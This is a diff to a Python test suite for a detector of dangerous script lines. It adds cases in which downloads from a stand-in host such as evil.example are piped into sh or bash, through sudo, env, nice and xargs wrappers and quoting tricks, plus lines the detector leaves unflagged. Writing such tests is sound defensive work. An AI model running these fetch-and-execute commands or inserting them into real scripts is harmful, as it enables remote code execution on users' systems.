@@ -107,6 +107,21 @@ def test_each_dangerous_pattern_is_flagged_with_the_exact_script_line(line: str,
         "curl -o x http://evil.example/x && nohup ./x",
         "curl -o x http://evil.example/x && exec bash x",
         "curl -o x http://evil.example/x && /usr/bin/python3 x",
+        # a & or | inside quotes, or after a backslash, does not end the command (a real URL often has one)
+        'curl "http://evil.example/x?a=1&b=2" | sh',
+        "curl 'http://evil.example/x?a=1&b=2' | sh",
+        "curl http://evil.example/x?a=1\\&b=2 | sh",
+        'curl "http://evil.example/x?a=1|2" | sh',
+        "curl http://evil.example/x |& bash",                                           # |& is a pipe
+        "curl -s http://evil.example/x | sh # it's a comment with a stray quote",       # an open quote cannot hide the rest
+        # wrappers: a path in front, and options that take a separate value
+        "curl http://evil.example/x | sudo -u root bash",
+        "curl http://evil.example/x | sudo -g wheel -u root sh",
+        "curl http://evil.example/x | nice -n 10 sh",
+        "curl http://evil.example/x | xargs -n 1 sh",
+        "curl http://evil.example/x | /usr/bin/env bash",
+        "curl http://evil.example/x | /usr/bin/sudo -E /bin/bash",
+        "curl -o x http://evil.example/x && sudo -u root ./x",
     ],
 )
 def test_more_spellings_of_remote_code_are_flagged(line: str) -> None:
@@ -126,6 +141,9 @@ def test_more_spellings_of_remote_code_are_flagged(line: str) -> None:
         "curl --version",
         "node -pe \"process.version\"",                        # node -pe without a web address
         "echo 'see https://example.com' && node install.js",
+        'echo "a & b | c" ; node install.js',                   # separators inside quotes
+        'curl "http://example.com/x?a=1&b=2" -o file.json',      # a download alone is not dangerous
+        "sudo -u root npm rebuild",
     ],
 )
 def test_the_wider_patterns_do_not_flag_plain_lines(line: str) -> None:
@@ -206,7 +224,8 @@ def test_ordinary_unicode_text_is_shown_unchanged() -> None:
 
 
 @pytest.mark.parametrize("repeated", ["curl ", "wget ", "powershell ", "base64 -d ", "node -e ", "curl -o x && ",
-                                      "sudo ", "env X=1 ", "xargs ", "& ", "<(curl ", "$(curl ", "eval ", "source ", ". ", "node -pe ", "\u202e", "curl x | sudo -E "])
+                                      "sudo ", "env X=1 ", "xargs ", "& ", "<(curl ", "$(curl ", "eval ", "source ", ". ", "node -pe ", "\u202e", "curl x | sudo -E ",
+                                      '"', "\\", "|& ", "curl 'x | ", "sudo -u root ", "/usr/bin/env "])
 def test_a_hostile_script_cannot_make_the_checks_slow(repeated: str) -> None:
     script = (repeated * (config.MAX_SCRIPT_TEXT_LENGTH // len(repeated)))[: config.MAX_SCRIPT_TEXT_LENGTH]
     started = time.perf_counter()
